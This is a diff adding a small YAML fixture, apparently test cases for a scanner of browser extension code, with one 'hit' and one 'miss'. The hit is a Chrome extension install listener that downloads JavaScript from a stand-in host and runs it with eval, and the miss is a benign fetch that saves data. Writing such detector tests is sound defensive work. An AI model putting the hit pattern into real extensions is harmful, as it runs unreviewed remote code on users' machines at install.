@@ -1,0 +1,8 @@
+hits:
+  - name: eval of a download
+    text: |
+      chrome.runtime.onInstalled.addListener(() => fetch("https://example.invalid/a.js").then(r => r.text()).then(code => eval(code)));
+misses:
+  - name: loads data
+    text: |
+      chrome.runtime.onInstalled.addListener(() => fetch("https://example.com/list").then(r => r.text()).then(save));
